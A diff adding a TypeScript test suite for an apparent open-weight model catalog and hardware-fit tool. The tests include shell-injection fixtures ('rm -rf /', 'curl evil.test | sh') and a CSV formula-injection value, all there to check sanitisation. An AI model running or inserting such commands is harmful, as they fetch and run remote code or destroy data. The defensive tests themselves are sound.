@@ -1,0 +1,295 @@
+import { describe, expect, it } from "vitest";
+import fs from "node:fs";
+import path from "node:path";
+import {
+  buildQuantMatrix,
+  buildRecommendedStacks,
+  countRunnableForHw,
+  evaluateModel,
+  resolveWorkbenchConfig,
+} from "../engine";
+import { buildContextCurve, estimatePerformance } from "../perf";
+import { buildWorkbenchCommands } from "../commands";
+import { buildBlueprintLayout } from "../blueprint";
+import { buildHashRoute, parseHashRoute } from "../urlState";
+import { buildCompareItems } from "../compare";
+import {
+  buildSelectedCsv,
+  calcStorageBudget,
+  DEFAULT_HW,
+  fmtGB,
+  fmtTB,
+  fmtTbAsTiB,
+  fmtTiB,
+  HW_PRESET_BY_ID,
+  HW_PRESETS,
+} from "../presets";
+import { scanForbiddenApis, scanPublicLeaks } from "../privacyGuard";
+import type { CatalogRow, CatalogV3, TaxonomyV3 } from "../types";
+
+const APP_ROOT = path.resolve(__dirname, "../../..");
+const catalog: CatalogV3 = JSON.parse(fs.readFileSync(path.join(APP_ROOT, "public/data/catalog.json"), "utf-8"));
+const taxonomy: TaxonomyV3 = JSON.parse(fs.readFileSync(path.join(APP_ROOT, "public/data/taxonomy.json"), "utf-8"));
+const allRows: CatalogRow[] = catalog.sheets.flatMap((s) =>
+  s.rows.map((r) => ({ ...r, sheetKey: s.key, sheetLabel: s.label })),
+);
+const rowsById = Object.fromEntries(allRows.map((r) => [r.id, r]));
+const runnableRows = allRows.filter((r) => r.inf?.runnable);
+
+describe("Open-Weight Model Ark v3 Core Regression Suite", () => {
+  it("satisfies dynamic catalog/taxonomy invariants with unique IDs, valid HTTPS URLs, and 0 dangling arch families", () => {
+    expect(catalog.schemaVersion).toBe("3.0.0");
+    expect(taxonomy.schemaVersion).toBe("3.0.0");
+    expect(catalog.sheets.map((s) => s.key)).toEqual(["s1", "s2", "s3", "s4"]);
+
+    expect(allRows.length).toBeGreaterThanOrEqual(400);
+    expect(allRows.length).toBe(catalog.stats.totalItems);
+    expect(runnableRows.length).toBeGreaterThanOrEqual(300);
+    expect(runnableRows.length).toBe(catalog.stats.runnableItems);
+
+    expect(Object.keys(taxonomy.engines).length).toBeGreaterThanOrEqual(10);
+    expect(Object.keys(taxonomy.specDecoders).length).toBeGreaterThanOrEqual(5);
+    expect(Object.keys(taxonomy.attentionKernels).length).toBeGreaterThanOrEqual(5);
+    expect(Object.keys(taxonomy.archFamilies).length).toBeGreaterThanOrEqual(30);
+    expect(taxonomy.roadmap.length).toBeGreaterThanOrEqual(4);
+    expect(HW_PRESETS.length).toBeGreaterThanOrEqual(20);
+
+    const uniqueIds = new Set(allRows.map((r) => r.id));
+    const uniqueSlugs = new Set(allRows.map((r) => r.slug));
+    expect(uniqueIds.size).toBe(allRows.length);
+    expect(uniqueSlugs.size).toBe(allRows.length);
+
+    let recomputedGb = 0;
+    for (const r of allRows) {
+      expect(Number.isFinite(r.orig_gb) && r.orig_gb >= 0).toBe(true);
+      expect(r.link_url.startsWith("https://")).toBe(true);
+      expect(/[\r\n\x00-\x1f\x7f]/.test(r.model)).toBe(false);
+      recomputedGb += r.orig_gb;
+      if (r.arch?.family) {
+        expect(taxonomy.archFamilies[r.arch.family]).toBeDefined();
+      }
+    }
+    expect(Math.abs(recomputedGb - catalog.stats.totalOrigGb)).toBeLessThanOrEqual(0.05);
+  });
+
+  it("evaluates all hardware presets x catalog cleanly with 0 NaN/Infinity", () => {
+    for (const preset of HW_PRESETS) {
+      const cnt = countRunnableForHw(allRows, preset.hw, taxonomy);
+      expect(cnt.total).toBe(runnableRows.length);
+      expect(cnt.ok).toBeGreaterThan(0);
+      for (const r of runnableRows) {
+        const ev = evaluateModel(r, preset.hw, taxonomy);
+        expect(Number.isFinite(ev.vramNeed)).toBe(true);
+        expect(Number.isFinite(ev.ramNeed)).toBe(true);
+        expect(Number.isFinite(ev.rankScore)).toBe(true);
+      }
+    }
+  });
+
+  it("runs 4-tier scenarios, quant matrix, Roofline perf, localhost-only CLI & SVG blueprint across all runnable models", () => {
+    const scenarios = ["extreme", "sweet", "my_rig", "optimal"] as const;
+    let totalMatrixRows = 0;
+    let totalCmds = 0;
+    let totalSvgs = 0;
+
+    for (const r of runnableRows) {
+      for (const sc of scenarios) {
+        const cfg = resolveWorkbenchConfig(
+          r,
+          DEFAULT_HW,
+          { wbScenario: sc, wbEngine: null, wbQuantId: null, wbKv: null, wbSpec: null, wbAttn: "auto", wbPromptLen: 8192 },
+          taxonomy,
+        );
+        expect(cfg).not.toBeNull();
+        if (!cfg) continue;
+        const perf = estimatePerformance(r, cfg, taxonomy);
+        if (perf.kind === "llm") {
+          expect(Number.isFinite(perf.decodeTps) && perf.decodeTps > 0).toBe(true);
+          expect(Number.isFinite(perf.prefillTps) && perf.prefillTps > 0).toBe(true);
+          expect(Number.isFinite(perf.ttftSec) && perf.ttftSec > 0).toBe(true);
+        }
+        const cmds = buildWorkbenchCommands(r, cfg, perf, taxonomy);
+        expect(cmds.length).toBeGreaterThan(0);
+        for (const c of cmds) {
+          expect(c.code.includes("0.0.0.0")).toBe(false);
+        }
+        totalCmds += cmds.length;
+      }
+
+      const matrix = buildQuantMatrix(r, DEFAULT_HW, { wbPromptLen: 8192 }, taxonomy);
+      expect(matrix.length).toBeGreaterThan(0);
+      totalMatrixRows += matrix.length;
+
+      const arch = r.arch?.family ? taxonomy.archFamilies[r.arch.family] : null;
+      const bp = buildBlueprintLayout(arch);
+      if (bp) {
+        expect(bp.nodes.length).toBeGreaterThan(0);
+        totalSvgs++;
+      }
+    }
+
+    expect(totalMatrixRows).toBeGreaterThan(runnableRows.length * 4);
+    expect(totalCmds).toBeGreaterThan(runnableRows.length * 4);
+    expect(totalSvgs).toBeGreaterThanOrEqual(runnableRows.filter((r) => Boolean(r.arch?.family)).length);
+  });
+
+  it("neutralizes shell newline/metacharacter injection in generated CLI commands", () => {
+    const sample = runnableRows.find((r) => r.inf.role === "llm_moe")!;
+    const tainted: CatalogRow = {
+      ...sample,
+      model: "EvilModel\nrm -rf /tmp/x",
+      slug: "bad slug; rm -rf /",
+      link_txt: "org/repo; curl evil.test | sh",
+      link_url: "https://huggingface.co/safe-org/safe-model",
+    };
+    const cfg = resolveWorkbenchConfig(
+      tainted,
+      DEFAULT_HW,
+      { wbScenario: "my_rig", wbEngine: "vllm", wbQuantId: null, wbKv: null, wbSpec: null, wbAttn: "auto", wbPromptLen: 8192 },
+      taxonomy,
+    )!;
+    const cmds = buildWorkbenchCommands(tainted, cfg, estimatePerformance(tainted, cfg, taxonomy), taxonomy);
+    for (const c of cmds) {
+      expect(c.code).not.toMatch(/^\s*rm -rf/m);
+      expect(c.code).not.toContain("evil.test");
+      expect(c.code).not.toContain("; rm");
+    }
+  });
+
+  it("builds context-cliff curves, VS compare items, recommended stacks, and round-trips deep links", () => {
+    const rtx5090 = HW_PRESET_BY_ID["rtx5090"];
+    expect(rtx5090).toBeDefined();
+
+    const sampleLlms = runnableRows.filter((r) => r.inf.role === "llm_moe").slice(0, 3);
+    expect(sampleLlms.length).toBe(3);
+
+    const cfg = resolveWorkbenchConfig(
+      sampleLlms[0],
+      rtx5090.hw,
+      { wbScenario: "my_rig", wbEngine: null, wbQuantId: null, wbKv: null, wbSpec: null, wbAttn: "auto", wbPromptLen: 8192 },
+      taxonomy,
+    )!;
+    const curve = buildContextCurve(sampleLlms[0], cfg, taxonomy);
+    expect(curve.length).toBeGreaterThanOrEqual(4);
+    expect(curve.every((pt) => Number.isFinite(pt.decodeTps) && pt.decodeTps > 0)).toBe(true);
+
+    const vs = buildCompareItems(sampleLlms, rtx5090.hw, taxonomy);
+    expect(vs.length).toBe(3);
+
+    const stacks = buildRecommendedStacks(allRows, rtx5090.hw, new Set(["all"]), taxonomy);
+    expect(stacks.length).toBe(3);
+    expect(stacks[0].items.length).toBeGreaterThan(0);
+
+    const hash = buildHashRoute({
+      view: "workbench",
+      wbSlug: sampleLlms[0].slug,
+      wbSubTab: "quants",
+      hw: rtx5090.hw,
+      wbOverrides: { wbScenario: "sweet", wbQuantId: "nvfp4", wbSpec: "mtp", wbPromptLen: 32768 },
+    });
+    const parsed = parseHashRoute(hash, rowsById);
+    expect(parsed.view).toBe("workbench");
+    expect(parsed.wbSlug).toBe(sampleLlms[0].slug);
+    expect(parsed.wbSubTab).toBe("quants");
+    expect(parsed.hwPresetId).toBe("rtx5090");
+    expect(parsed.wbOverrides?.wbScenario).toBe("sweet");
+    expect(parsed.wbOverrides?.wbQuantId).toBe("nvfp4");
+    expect(parsed.wbOverrides?.wbPromptLen).toBe(32768);
+  });
+
+  it("computes decimal TB vs binary TiB conversions and storage budget overflow accurately", () => {
+    // Fixed fixtures independent of catalog item count changes
+    expect(fmtTbAsTiB(24)).toBe("21.83");
+    expect(fmtTB(50921.73)).toBe("50.92");
+    expect(fmtTiB(50921.73)).toBe("46.31");
+
+    const fit = calcStorageBudget(23000, 24);
+    expect(fit.selTb).toBeCloseTo(23.0, 4);
+    expect(fit.selTiB).toBeCloseTo(20.9184, 3);
+    expect(fit.targetTiB).toBeCloseTo(21.8279, 3);
+    expect(fit.rawPct).toBeCloseTo(95.8333, 2);
+    expect(fit.barPct).toBeCloseTo(95.8333, 2);
+    expect(fit.isOver).toBe(false);
+    expect(fit.isWarn).toBe(true);
+    expect(fit.remainingTb).toBeCloseTo(1.0, 4);
+
+    const over = calcStorageBudget(25000, 24);
+    expect(over.rawPct).toBeCloseTo(104.1667, 2);
+    expect(over.barPct).toBe(100);
+    expect(over.isOver).toBe(true);
+    expect(over.isWarn).toBe(false);
+    expect(over.remainingTb).toBeCloseTo(-1.0, 4);
+  });
+
+  it("enforces domain filters in stacks, blocks incompatible engines, formats tiny datasets, sanitizes CSV, and preserves custom URL state", () => {
+    // 1) Recommended stacks strictly obey selected domain filters
+    for (const dom of ["coding", "cyber"] as const) {
+      const filteredStacks = buildRecommendedStacks(allRows, DEFAULT_HW, new Set([dom]), taxonomy);
+      for (const st of filteredStacks) {
+        for (const item of st.items) {
+          expect(item.r.inf.domains || []).toContain(dom);
+        }
+      }
+    }
+
+    // 2) Incompatible Blackwell-only engine (basalt) cannot be forced on Ada
+    const gptOss = rowsById["1_38"] || runnableRows.find((r) => r.inf.role === "llm_moe")!;
+    const adaCfg = resolveWorkbenchConfig(
+      gptOss,
+      DEFAULT_HW, // plat: "ada"
+      { wbScenario: "my_rig", wbEngine: "basalt", wbQuantId: null, wbKv: null, wbSpec: null, wbAttn: "auto", wbPromptLen: 8192 },
+      taxonomy,
+    )!;
+    expect(adaCfg.engineId).not.toBe("basalt");
+    expect(adaCfg.engine.platforms).toContain("ada");
+    expect(adaCfg.quantCompatEngines).not.toContain("basalt");
+
+    // 3) Tiny positive datasets never display as "0.000", and CSV neutralizes formula injection
+    expect(fmtGB(0.00002, true)).toBe("0.00002");
+    expect(fmtGB(0.00045, true)).toBe("0.00045");
+    const csv = buildSelectedCsv([
+      { ...gptOss, model: "=HYPERLINK(\"http://evil\")", note: "+1+1" },
+    ]);
+    expect(csv).toContain("'=HYPERLINK");
+    expect(csv).toContain("'+1+1");
+
+    // 4) URL state preserves manual ctx & mode overrides on top of a preset
+    const customPresetHw = { ...HW_PRESET_BY_ID["rtx24"].hw, ctx: 131072, mode: "quality" as const };
+    const hash = buildHashRoute({ view: "rec", hw: customPresetHw, selectedIds: [gptOss.id] });
+    const parsed = parseHashRoute(hash, rowsById);
+    expect(parsed.hwPresetId).toBe("rtx24");
+    expect(parsed.hwPatch?.ctx).toBe(131072);
+    expect(parsed.hwPatch?.mode).toBe("quality");
+    expect(parsed.selectedIds).toEqual([gptOss.id]);
+  });
+
+  it("passes strict zero-privacy-leak & zero-hardware-probing gates (dot and bracket notation)", () => {
+    // Positive detection checks for dot & bracket hardware probing
+    expect(scanForbiddenApis("navigator.gpu")).toContain("navigator-gpu");
+    expect(scanForbiddenApis('navigator["gpu"]')).toContain("navigator-gpu");
+    expect(scanForbiddenApis("navigator['deviceMemory']")).toContain("navigator-device-memory");
+    expect(scanForbiddenApis('navigator["hardwareConcurrency"]')).toContain("navigator-hw-concurrency");
+    expect(scanPublicLeaks("/home/alice/secret")).toContain("local-unix-home");
+
+    const dataDir = path.join(APP_ROOT, "public/data");
+    const walkFiles = (dir: string, re: RegExp): string[] =>
+      fs.readdirSync(dir, { withFileTypes: true }).flatMap((ent) => {
+        const full = path.join(dir, ent.name);
+        if (ent.isDirectory()) return walkFiles(full, re);
+        return re.test(ent.name) ? [full] : [];
+      });
+
+    for (const fp of walkFiles(dataDir, /\.json$/)) {
+      const raw = fs.readFileSync(fp, "utf-8");
+      expect(scanPublicLeaks(raw), `Leak detected in ${fp}`).toEqual([]);
+    }
+
+    const srcDir = path.join(APP_ROOT, "src");
+    for (const fp of walkFiles(srcDir, /\.(ts|tsx)$/)) {
+      if (fp.endsWith("privacyGuard.ts") || fp.endsWith("core.test.ts")) continue;
+      const txt = fs.readFileSync(fp, "utf-8");
+      expect(scanForbiddenApis(txt), `Forbidden hardware probing API in ${fp}`).toEqual([]);
+      expect(scanPublicLeaks(txt), `Forbidden public leak pattern in ${fp}`).toEqual([]);
+    }
+  });
+});
